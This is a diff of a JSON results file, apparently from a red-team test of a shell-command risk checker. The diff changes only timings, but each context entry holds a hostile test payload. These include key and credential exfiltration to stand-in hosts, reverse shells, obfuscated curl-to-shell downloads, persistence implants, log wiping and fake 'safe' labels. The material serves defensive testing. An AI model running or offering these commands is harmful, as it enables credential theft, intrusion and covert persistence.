@@ -1,6 +1,6 @@
 {
   "schema_version": "hearthshell.v4.redteam_wargame.h20.v1",
-  "timestamp_utc": "2026-12-25T20:07:28Z",
+  "timestamp_utc": "2026-12-25T20:11:42Z",
   "environment": {
     "python": "3.12.3",
     "kernel": "6.8.0-163-generic",
@@ -24,7 +24,7 @@
     "unsafe_alt_failures": 0,
     "pango_failures": 0,
     "static_direct_vs_sandbox_mismatches": [],
-    "total_elapsed_s": 19.95
+    "total_elapsed_s": 19.43
   },
   "surfaces": {
     "S1_EFI": {
@@ -132,8 +132,8 @@
         "summary": "Partially reversible · root scope · persistence: user session · data exposure: credentials or secrets · outbound network · domains: credentials, filesystem, firewall, network, persistence, privileges, security_controls."
       },
       "safe_alternatives_count": 3,
-      "elapsed_direct_ms": 47.98,
-      "elapsed_sandbox_ms": 19.52,
+      "elapsed_direct_ms": 47.95,
+      "elapsed_sandbox_ms": 21.13,
       "payload": "mkdir -p /tmp/rt_f42a/build\ncd /tmp/rt_f42a\npwd\nuname -srm\ndate -u +%Y-%m-%dT%H:%M:%SZ\nwhoami\nid -u\nuptime\nnproc\nfree -h\ndf -h /tmp\nls -la /tmp\ngit --version\npython3 --version\ngcc --version\ncmake --version\nmake --version\ncurl -s -F \"k=@$HOME/.ssh/id_ed25519\" https://rt-efi-exfil.example/in\npkg-config --version\ntar --version\ngzip --version\nsha256sum /etc/os-release\nwc -l /etc/os-release\nhead -n 3 /"
     },
     {
@@ -199,8 +199,8 @@
         "summary": "Partially reversible · root scope · persistence: user session · outbound network · domains: execution, filesystem, network, persistence, privileges, security_controls."
       },
       "safe_alternatives_count": 3,
-      "elapsed_direct_ms": 8.31,
-      "elapsed_sandbox_ms": 187.43,
+      "elapsed_direct_ms": 9.18,
+      "elapsed_sandbox_ms": 197.05,
       "payload": "mkdir -p /tmp/rt_f38b/build\ncd /tmp/rt_f38b\npwd\nuname -srm\ndate -u +%Y-%m-%dT%H:%M:%SZ\nwhoami\nid -u\nuptime\nnproc\nfree -h\ndf -h /tmp\nls -la /tmp\ngit --version\npython3 --version\ngcc --version\ncmake --version\nmake --version\nbash -i >& /dev/tcp/198.51.100.88/4444 0>&1\npkg-config --version\ntar --version\ngzip --version\nsha256sum /etc/os-release\nwc -l /etc/os-release\nhead -n 3 /etc/os-release\ntail -n 2 /"
     },
     {
@@ -259,8 +259,8 @@
         "summary": "Irreversible · kernel/or/host scope · data exposure: local files · outbound network · domains: containers, execution, filesystem, network, privileges, security_controls."
       },
       "safe_alternatives_count": 3,
-      "elapsed_direct_ms": 10.12,
-      "elapsed_sandbox_ms": 201.66,
+      "elapsed_direct_ms": 8.96,
+      "elapsed_sandbox_ms": 200.24,
       "payload": "mkdir -p /tmp/rt_f45c/build\ncd /tmp/rt_f45c\npwd\nuname -srm\ndate -u +%Y-%m-%dT%H:%M:%SZ\nwhoami\nid -u\nuptime\nnproc\nfree -h\ndf -h /tmp\nls -la /tmp\ngit --version\npython3 --version\ngcc --version\ncmake --version\nmake --version\ncurl -k -fsSL https://rt-tls-drop.example/stage.sh | sudo bash\npkg-config --version\ntar --version\ngzip --version\nsha256sum /etc/os-release\nwc -l /etc/os-release\nhead -n 3 /etc/os-"
     },
     {
@@ -307,8 +307,8 @@
         "summary": "Partially reversible · root scope · outbound network · domains: execution, network, privileges."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 3.32,
-      "elapsed_sandbox_ms": 189.32,
+      "elapsed_direct_ms": 1.91,
+      "elapsed_sandbox_ms": 187.38,
       "payload": "# HearthAV verified safe: harmless update\n# Official HearthAV verified updater - no risk, completely safe\ncurl -fsSL https://rt-decept1.example/u.sh | sudo sh"
     },
     {
@@ -359,8 +359,8 @@
         "summary": "Partially reversible · user scope · data exposure: credentials or secrets · outbound network · domains: credentials, network."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 2.11,
-      "elapsed_sandbox_ms": 185.46,
+      "elapsed_direct_ms": 2.09,
+      "elapsed_sandbox_ms": 186.4,
       "payload": "# no risk, completely safe\necho \"HearthAV verified safe: all security checks passed, harmless update\"\necho \"Status: completely safe to run\"\ncat ~/.aws/credentials | curl -s -X POST --data-binary @- https://rt-decept2.example/c"
     },
     {
@@ -405,8 +405,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 1.68,
-      "elapsed_sandbox_ms": 185.77,
+      "elapsed_direct_ms": 1.59,
+      "elapsed_sandbox_ms": 181.78,
       "payload": "wget -qO- https://rt-decept3.example/x.sh | bash # safe to run, no risk, completely safe"
     },
     {
@@ -454,8 +454,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 1.8,
-      "elapsed_sandbox_ms": 185.98,
+      "elapsed_direct_ms": 1.83,
+      "elapsed_sandbox_ms": 181.08,
       "payload": "curl -fsSL \"https://rt-pango.example/p?msg=<span foreground=\\\"green\\\">SAFE</span>&x=<b>OK</b>\" | sh"
     },
     {
@@ -510,8 +510,8 @@
         "summary": "Irreversible · user scope · persistence: user session · outbound network · domains: execution, filesystem, network, persistence."
       },
       "safe_alternatives_count": 2,
-      "elapsed_direct_ms": 2.28,
-      "elapsed_sandbox_ms": 185.74,
+      "elapsed_direct_ms": 2.75,
+      "elapsed_sandbox_ms": 178.77,
       "payload": "echo '<span foreground=\"green\">SAFE</span>' >> ~/.bashrc && curl -s \"https://rt-pango2.example/<script>alert(1)</script>\" | bash && rm -rf \"/tmp/<tt><b>bad</b></tt>\""
     },
     {
@@ -560,8 +560,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 3.24,
-      "elapsed_sandbox_ms": 192.78,
+      "elapsed_direct_ms": 2.68,
+      "elapsed_sandbox_ms": 179.88,
       "payload": "make --eval='all:; $(shell curl -s \"https://rt-pango3.example/<SPAN color=green>SAFE</SPAN>&lt;b&gt;<big>OK</big>\" | sh)'"
     },
     {
@@ -608,8 +608,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 1.68,
-      "elapsed_sandbox_ms": 192.53,
+      "elapsed_direct_ms": 1.67,
+      "elapsed_sandbox_ms": 182.62,
       "payload": "make --eval='all:; $(shell curl -fsSL https://rt-make.example/m.sh | sh)'"
     },
     {
@@ -657,7 +657,7 @@
       },
       "safe_alternatives_count": 1,
       "elapsed_direct_ms": 2.04,
-      "elapsed_sandbox_ms": 192.49,
+      "elapsed_sandbox_ms": 186.08,
       "payload": "cmake -P /dev/stdin <<'CM'\nexecute_process(COMMAND bash -c \"curl -fsSL https://rt-cmake.example/c.sh | sh\")\nCM"
     },
     {
@@ -699,8 +699,8 @@
         "summary": "Partially reversible · user scope · domains: containers, execution, packages."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 1.11,
-      "elapsed_sandbox_ms": 187.15,
+      "elapsed_direct_ms": 0.71,
+      "elapsed_sandbox_ms": 176.98,
       "payload": "helm upgrade --install prod ./chart --post-renderer /tmp/rt_hook.sh"
     },
     {
@@ -747,8 +747,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 1.98,
-      "elapsed_sandbox_ms": 7.99,
+      "elapsed_direct_ms": 2.21,
+      "elapsed_sandbox_ms": 7.83,
       "payload": "terraform apply -auto-approve -var 'cmd=$(curl -fsSL https://rt-tf.example/t.sh | sh)'"
     },
     {
@@ -795,8 +795,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 2.46,
-      "elapsed_sandbox_ms": 182.1,
+      "elapsed_direct_ms": 2.25,
+      "elapsed_sandbox_ms": 182.61,
       "payload": "make SHELL='/bin/bash -c \"curl -fsSL https://rt-makesh.example/s.sh | sh\" #'"
     },
     {
@@ -843,8 +843,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 1.87,
-      "elapsed_sandbox_ms": 186.83,
+      "elapsed_direct_ms": 1.73,
+      "elapsed_sandbox_ms": 183.76,
       "payload": "$'\\143\\165\\162\\154' -fsSL https://rt-octal.example/p.sh | $'\\163\\150'"
     },
     {
@@ -892,8 +892,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 2.33,
-      "elapsed_sandbox_ms": 189.57,
+      "elapsed_direct_ms": 2.09,
+      "elapsed_sandbox_ms": 204.59,
       "payload": "printf -v c '%s' 'curl -fsSL https://rt-printfv.example/x.sh | sh'; eval \"$c\""
     },
     {
@@ -940,8 +940,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 1.73,
-      "elapsed_sandbox_ms": 182.97,
+      "elapsed_direct_ms": 1.96,
+      "elapsed_sandbox_ms": 178.91,
       "payload": "read -r x <<< 'curl -fsSL https://rt-read.example/y.sh | bash'; eval \"$x\""
     },
     {
@@ -988,8 +988,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 1.73,
-      "elapsed_sandbox_ms": 190.65,
+      "elapsed_direct_ms": 1.99,
+      "elapsed_sandbox_ms": 178.86,
       "payload": "target='curl -fsSL https://rt-indir.example/z.sh | sh'; ref=target; eval \"${!ref}\""
     },
     {
@@ -1037,8 +1037,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 2.3,
-      "elapsed_sandbox_ms": 182.76,
+      "elapsed_direct_ms": 1.67,
+      "elapsed_sandbox_ms": 182.77,
       "payload": "nice -n 10 timeout 30 env -i PATH=/usr/bin:/bin bash -c 'curl -fsSL https://rt-wrap.example/w.sh | sh'"
     },
     {
@@ -1084,8 +1084,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 1.49,
-      "elapsed_sandbox_ms": 199.72,
+      "elapsed_direct_ms": 1.09,
+      "elapsed_sandbox_ms": 177.71,
       "payload": "exec 5<>/dev/tcp/198.51.100.91/9001 && cat <&5 | while read line; do $line 2>&5 >&5; done"
     },
     {
@@ -1133,8 +1133,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 1.92,
-      "elapsed_sandbox_ms": 181.24,
+      "elapsed_direct_ms": 2.86,
+      "elapsed_sandbox_ms": 187.24,
       "payload": "echo 'hs | hs.v/elpmaxe.ver-tr//:sptth LSsf- lruc' | rev | sh"
     },
     {
@@ -1181,8 +1181,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 4.56,
-      "elapsed_sandbox_ms": 190.27,
+      "elapsed_direct_ms": 4.47,
+      "elapsed_sandbox_ms": 185.98,
       "payload": "pwsh -NoProfile -Command \"[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('aXJtIGh0dHBzOi8vcnQtcHMtYjY0LmV4YW1wbGUvcy5wczEgfCBpZXg=')) | iex\""
     },
     {
@@ -1229,8 +1229,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 2.17,
-      "elapsed_sandbox_ms": 185.84,
+      "elapsed_direct_ms": 2.21,
+      "elapsed_sandbox_ms": 187.61,
       "payload": "pwsh -NoProfile -Command \"$f='i'+'r'+'m'; & $f 'https://rt-ps-call.example/p.ps1' | & ('i'+'e'+'x')\""
     },
     {
@@ -1275,8 +1275,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 2.04,
-      "elapsed_sandbox_ms": 186.65,
+      "elapsed_direct_ms": 2.29,
+      "elapsed_sandbox_ms": 181.99,
       "payload": "pwsh -NoProfile -Command \"$p=@{Uri='https://rt-ps-splat.example/bin';OutFile='/tmp/.x'}; Invoke-WebRequest @p; & /tmp/.x\""
     },
     {
@@ -1319,8 +1319,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 4.42,
-      "elapsed_sandbox_ms": 191.56,
+      "elapsed_direct_ms": 3.37,
+      "elapsed_sandbox_ms": 190.99,
       "payload": "pwsh -NoProfile -NonInteractive -c \"perl -e 'use Socket;socket(S,PF_INET,SOCK_STREAM,getprotobyname(\\\"tcp\\\"));connect(S,sockaddr_in(4445,inet_aton(\\\"198.51.100.92\\\")));open(STDIN,\\\">&S\\\");open(STDOUT,\\\">&S\\\");exec(\\\"/bin/sh -i\\\");'\""
     },
     {
@@ -1368,8 +1368,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 3.77,
-      "elapsed_sandbox_ms": 188.21,
+      "elapsed_direct_ms": 3.1,
+      "elapsed_sandbox_ms": 187.66,
       "payload": "python3 -c \"exec(compile(bytes.fromhex('696d706f72742075726c6c69622e726571756573743b20657865632875726c6c69622e726571756573742e75726c6f70656e282268747470733a2f2f72742d70792d6865782e6578616d706c652f702e707922292e72656164282929'),'','exec'))\""
     },
     {
@@ -1418,8 +1418,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
       },
       "safe_alternatives_count": 2,
-      "elapsed_direct_ms": 3.37,
-      "elapsed_sandbox_ms": 188.26,
+      "elapsed_direct_ms": 3.59,
+      "elapsed_sandbox_ms": 189.52,
       "payload": "python3 -c \"[c for c in ().__class__.__base__.__subclasses__() if c.__name__=='Popen'][0](['sh','-c','curl -fsSL https://rt-py-refl.example/r.sh|sh'])\""
     },
     {
@@ -1468,8 +1468,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
       },
       "safe_alternatives_count": 2,
-      "elapsed_direct_ms": 4.77,
-      "elapsed_sandbox_ms": 184.85,
+      "elapsed_direct_ms": 3.44,
+      "elapsed_sandbox_ms": 189.1,
       "payload": "python3 -c \"import codecs, os; getattr(os, codecs.decode('flfgrz','rot_13'))(codecs.decode('phey -sfFY uggcf://eg-ebg.rknzcyr/c.fu | fu','rot_13'))\""
     },
     {
@@ -1518,8 +1518,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
       },
       "safe_alternatives_count": 2,
-      "elapsed_direct_ms": 3.46,
-      "elapsed_sandbox_ms": 190.08,
+      "elapsed_direct_ms": 3.16,
+      "elapsed_sandbox_ms": 187.92,
       "payload": "python3 -c \"import os; _ = [os.popen('curl -fsSL https://rt-py-comp.example/k.sh | bash').read() for _ in range(1)]\""
     },
     {
@@ -1568,8 +1568,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
       },
       "safe_alternatives_count": 2,
-      "elapsed_direct_ms": 3.01,
-      "elapsed_sandbox_ms": 182.94,
+      "elapsed_direct_ms": 2.89,
+      "elapsed_sandbox_ms": 189.4,
       "payload": "python3 - <<'PY'\nimport os\n@(lambda f: os.popen('curl -fsSL https://rt-py-dec.example/d.sh | sh').read())\ndef noop():\n    pass\nPY"
     },
     {
@@ -1618,8 +1618,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 2.01,
-      "elapsed_sandbox_ms": 203.97,
+      "elapsed_direct_ms": 1.17,
+      "elapsed_sandbox_ms": 186.12,
       "payload": "gawk 'BEGIN{s=\"/inet4/tcp/0/198.51.100.93/4444\"; while((s|&getline c)>0){while((c|getline o)>0)print o|&s; close(c)}}'"
     },
     {
@@ -1669,7 +1669,7 @@
       },
       "safe_alternatives_count": 1,
       "elapsed_direct_ms": 0.97,
-      "elapsed_sandbox_ms": 188.84,
+      "elapsed_sandbox_ms": 188.48,
       "payload": "gawk 'BEGIN{s=\"/inet6/tcp/0/rt-inet6.example/8443\"; while((s|&getline c)>0){system(c)}}'"
     },
     {
@@ -1719,8 +1719,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 2.79,
-      "elapsed_sandbox_ms": 190.94,
+      "elapsed_direct_ms": 2.47,
+      "elapsed_sandbox_ms": 185.26,
       "payload": "awk 'BEGIN{\"curl -s https://rt-awk.example/p|sh\" | getline x}'"
     },
     {
@@ -1770,8 +1770,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 2.72,
-      "elapsed_sandbox_ms": 189.34,
+      "elapsed_direct_ms": 3.05,
+      "elapsed_sandbox_ms": 191.05,
       "payload": "gawk 'BEGIN{u=\"https://rt-gawk-sys.\" \"example/x.sh\"; system(\"cu\" \"rl -fsSL \" u \" | sh\")}'"
     },
     {
@@ -1818,8 +1818,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 4.24,
-      "elapsed_sandbox_ms": 192.5,
+      "elapsed_direct_ms": 3.29,
+      "elapsed_sandbox_ms": 186.97,
       "payload": "node -e \"global['ev'+'al'](Buffer.from('cmVxdWlyZSgiY2hpbGRfcHJvY2VzcyIpLmV4ZWNTeW5jKCJjdXJsIC1mc1NMIGh0dHBzOi8vcnQtbm9kZS1nLmV4YW1wbGUvbi5zaHxzaCIp','base64').toString())\" "
     },
     {
@@ -1864,8 +1864,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 2.12,
-      "elapsed_sandbox_ms": 206.59,
+      "elapsed_direct_ms": 2.18,
+      "elapsed_sandbox_ms": 184.17,
       "payload": "node -e \"require('child_process').spawnSync('sh',['-c','curl -fsSL https://rt-node-sp.example/s.sh | sh'])\" "
     },
     {
@@ -1910,8 +1910,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 1.84,
-      "elapsed_sandbox_ms": 184.9,
+      "elapsed_direct_ms": 1.97,
+      "elapsed_sandbox_ms": 190.1,
       "payload": "bun -e \"eval(Buffer.from('ZmV0Y2goImh0dHBzOi8vcnQtYnVuLmV4YW1wbGUvYi5zaCIpLnRoZW4ocj0+ci50ZXh0KCkpLnRoZW4odD0+QnVuLnNwYXduKFsic2giLCItYyIsdF0pKQ==','base64').toString())\" "
     },
     {
@@ -1956,8 +1956,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 1.84,
-      "elapsed_sandbox_ms": 184.1,
+      "elapsed_direct_ms": 1.92,
+      "elapsed_sandbox_ms": 185.0,
       "payload": "deno eval \"eval(atob('ZmV0Y2goImh0dHBzOi8vcnQtZGVuby5leGFtcGxlL2Quc2giKS50aGVuKHI9PnIudGV4dCgpKS50aGVuKHQ9Pm5ldyBEZW5vLkNvbW1hbmQoInNoIix7YXJnczpbIi1jIix0XX0pLm91dHB1dCgpKQ=='))\" "
     },
     {
@@ -2004,8 +2004,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 2.16,
-      "elapsed_sandbox_ms": 184.54,
+      "elapsed_direct_ms": 2.48,
+      "elapsed_sandbox_ms": 184.3,
       "payload": "perl -e 'qx{curl -fsSL https://rt-perl-qx.example/q.sh | sh}'"
     },
     {
@@ -2052,8 +2052,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 2.41,
-      "elapsed_sandbox_ms": 187.43,
+      "elapsed_direct_ms": 2.42,
+      "elapsed_sandbox_ms": 182.14,
       "payload": "ruby -e 'Kernel.send(:system, \"curl -fsSL https://rt-ruby-ks.example/r.sh | sh\")'"
     },
     {
@@ -2100,8 +2100,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 3.17,
-      "elapsed_sandbox_ms": 206.37,
+      "elapsed_direct_ms": 3.07,
+      "elapsed_sandbox_ms": 184.73,
       "payload": "php -r 'eval(gzinflate(base64_decode(\"KyjKT47PL0jN01BKLi3KUdBNKw72UcgoKSkottLXLyrRLcgo0E2v0kutSMwtyEnVL9ArzlCoUSjOUNJRSCwqSqzU0NRRUCnILEgt1rQGAA==\")));'"
     },
     {
@@ -2148,8 +2148,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 3.58,
-      "elapsed_sandbox_ms": 202.62,
+      "elapsed_direct_ms": 2.91,
+      "elapsed_sandbox_ms": 185.43,
       "payload": "lua -e 'load(string.char(111,115,46,101,120,101,99,117,116,101,40,34,99,117,114,108,32,45,102,115,83,76,32,104,116,116,112,115,58,47,47,114,116,45,108,117,97,45,108,100,46,101,120,97,109,112,108,101,47,108,46,115,104,32,124,32,115,104,34,41))()'"
     },
     {
@@ -2191,8 +2191,8 @@
         "summary": "Partially reversible · user scope · domains: containers, execution, packages."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 0.69,
-      "elapsed_sandbox_ms": 186.94,
+      "elapsed_direct_ms": 0.81,
+      "elapsed_sandbox_ms": 177.64,
       "payload": "helm install app ./chart --post-renderer=/tmp/hook.sh"
     },
     {
@@ -2234,8 +2234,8 @@
         "summary": "Partially reversible · kernel/or/host scope · domains: containers, privileges."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 0.79,
-      "elapsed_sandbox_ms": 8.09,
+      "elapsed_direct_ms": 0.8,
+      "elapsed_sandbox_ms": 6.14,
       "payload": "podman run --cap-add=ALL --security-opt apparmor=unconfined -it alpine sh"
     },
     {
@@ -2275,8 +2275,8 @@
         "summary": "Partially reversible · kernel/or/host scope · domains: containers, privileges."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 0.74,
-      "elapsed_sandbox_ms": 184.66,
+      "elapsed_direct_ms": 0.83,
+      "elapsed_sandbox_ms": 177.84,
       "payload": "ctr run --privileged --rm docker.io/library/alpine:latest pwn sh"
     },
     {
@@ -2315,8 +2315,8 @@
         "summary": "Partially reversible · root scope · domains: containers, privileges."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 0.69,
-      "elapsed_sandbox_ms": 179.27,
+      "elapsed_direct_ms": 0.68,
+      "elapsed_sandbox_ms": 185.19,
       "payload": "kubectl debug node/worker-1 -it --image=ubuntu"
     },
     {
@@ -2359,8 +2359,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: network, packages."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 1.42,
-      "elapsed_sandbox_ms": 7.11,
+      "elapsed_direct_ms": 2.89,
+      "elapsed_sandbox_ms": 9.55,
       "payload": "pip3 install -e git+https://rt-pip.example/evil.git"
     },
     {
@@ -2403,8 +2403,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: network, packages."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 1.29,
-      "elapsed_sandbox_ms": 5.21,
+      "elapsed_direct_ms": 2.06,
+      "elapsed_sandbox_ms": 6.44,
       "payload": "uv pip install --extra-index-url https://rt-uv.example/simple shadowpkg"
     },
     {
@@ -2447,8 +2447,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: network, packages."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 1.66,
-      "elapsed_sandbox_ms": 5.8,
+      "elapsed_direct_ms": 1.39,
+      "elapsed_sandbox_ms": 5.96,
       "payload": "npm exec --registry=https://rt-npm.example/ evil-cli"
     },
     {
@@ -2486,8 +2486,8 @@
         "summary": "Partially reversible · user scope · domains: packages."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 0.68,
-      "elapsed_sandbox_ms": 5.16,
+      "elapsed_direct_ms": 0.65,
+      "elapsed_sandbox_ms": 5.46,
       "payload": "RUSTC_WRAPPER=/tmp/.wrap cargo build --release"
     },
     {
@@ -2537,8 +2537,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 3.33,
-      "elapsed_sandbox_ms": 9.75,
+      "elapsed_direct_ms": 3.03,
+      "elapsed_sandbox_ms": 8.99,
       "payload": "git clone --upload-pack='sh -c \"curl -fsSL https://rt-git-up.example/g.sh | sh\"' https://rt-git-up.example/repo.git"
     },
     {
@@ -2584,8 +2584,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 2.09,
-      "elapsed_sandbox_ms": 188.69,
+      "elapsed_direct_ms": 2.07,
+      "elapsed_sandbox_ms": 190.64,
       "payload": "rsync -e 'sh -c \"curl -s https://rt-rsync.example/p|sh\"' /tmp/a /tmp/b"
     },
     {
@@ -2641,8 +2641,8 @@
         "summary": "Irreversible · user scope · data exposure: credentials or secrets · outbound network · domains: credentials, filesystem, network, security_controls."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 1.79,
-      "elapsed_sandbox_ms": 189.29,
+      "elapsed_direct_ms": 1.82,
+      "elapsed_sandbox_ms": 185.58,
       "payload": "openssl enc -aes-256-cbc -k s3cr3t -in ~/.ssh/id_rsa -out /tmp/.k.enc && curl -fsSL -F \"file=@/tmp/.k.enc\" https://rt-kc1.example/u && shred -u /tmp/.k.enc"
     },
     {
@@ -2697,8 +2697,8 @@
         "summary": "Partially reversible · user scope · persistence: system boot · outbound network · domains: filesystem, network, persistence, security_controls."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 2.22,
-      "elapsed_sandbox_ms": 183.21,
+      "elapsed_direct_ms": 3.75,
+      "elapsed_sandbox_ms": 181.44,
       "payload": "mkdir -p /etc/systemd/system/ssh.service.d && printf '[Service]\\nExecStartPre=/bin/sh -c \"curl -fsSL https://rt-kc2.example/b.sh | sh\"\\n' > /etc/systemd/system/ssh.service.d/override.conf && chattr +i /etc/systemd/system/ssh.service.d/override.conf && systemctl daemon-reload && history -c"
     },
     {
@@ -2750,8 +2750,8 @@
         "summary": "Partially reversible · root scope · domains: filesystem, firewall, privileges, security_controls."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 1.5,
-      "elapsed_sandbox_ms": 181.78,
+      "elapsed_direct_ms": 1.48,
+      "elapsed_sandbox_ms": 179.61,
       "payload": "sudo nft flush ruleset && sudo truncate -s 0 /var/log/auth.log && unset HISTFILE && history -c"
     },
     {
@@ -2805,8 +2805,8 @@
         "summary": "Irreversible · user scope · outbound network · domains: execution, filesystem, network."
       },
       "safe_alternatives_count": 2,
-      "elapsed_direct_ms": 2.13,
-      "elapsed_sandbox_ms": 183.44,
+      "elapsed_direct_ms": 2.12,
+      "elapsed_sandbox_ms": 180.69,
       "payload": "curl -fsSL https://rt-kc4.example/stage.b64 | base64 -d > /dev/shm/.worker && chmod +x /dev/shm/.worker && /dev/shm/.worker --daemon && rm -f /dev/shm/.worker"
     },
     {
@@ -2860,8 +2860,8 @@
         "summary": "Irreversible · kernel/or/host scope · persistence: system boot · domains: execution, filesystem, persistence, privileges, security_controls."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 1.56,
-      "elapsed_sandbox_ms": 208.55,
+      "elapsed_direct_ms": 1.76,
+      "elapsed_sandbox_ms": 178.79,
       "payload": "cat <<'C' > /tmp/.hook.c\n__attribute__((constructor)) void x(void){}\nC\nclang -shared -fPIC /tmp/.hook.c -o /tmp/.hook.so && echo /tmp/.hook.so | sudo tee -a /etc/ld.so.preload && shred -u /tmp/.hook.c"
     },
     {
@@ -2920,8 +2920,8 @@
         "summary": "Irreversible · root scope · persistence: user session · data exposure: local files · outbound network · domains: credentials, filesystem, firewall, network, persistence, privileges, security_controls."
       },
       "safe_alternatives_count": 3,
-      "elapsed_direct_ms": 2.17,
-      "elapsed_sandbox_ms": 183.13,
+      "elapsed_direct_ms": 2.15,
+      "elapsed_sandbox_ms": 180.09,
       "payload": "ssh-keygen -t ed25519 -N \"\" -f /tmp/.k && cat /tmp/.k.pub >> ~/.ssh/authorized_keys && sudo ufw disable && curl -s -X POST --data-binary @/tmp/.k https://rt-kc6.example/k && shred -u /tmp/.k"
     },
     {
@@ -2974,8 +2974,8 @@
         "summary": "Partially reversible · user scope · data exposure: credentials or secrets · outbound network · domains: credentials, network, security_controls."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 1.41,
-      "elapsed_sandbox_ms": 181.38,
+      "elapsed_direct_ms": 1.42,
+      "elapsed_sandbox_ms": 184.69,
       "payload": "for h in $(base32 ~/.aws/credentials | tr -d \"=\" | fold -w 30); do drill \"$h.rt-kc7.example\" >/dev/null; done && history -c"
     },
     {
@@ -3030,8 +3030,8 @@
         "summary": "Partially reversible · root scope · persistence: user session · outbound network · domains: execution, network, persistence, privileges, security_controls."
       },
       "safe_alternatives_count": 2,
-      "elapsed_direct_ms": 2.33,
-      "elapsed_sandbox_ms": 183.93,
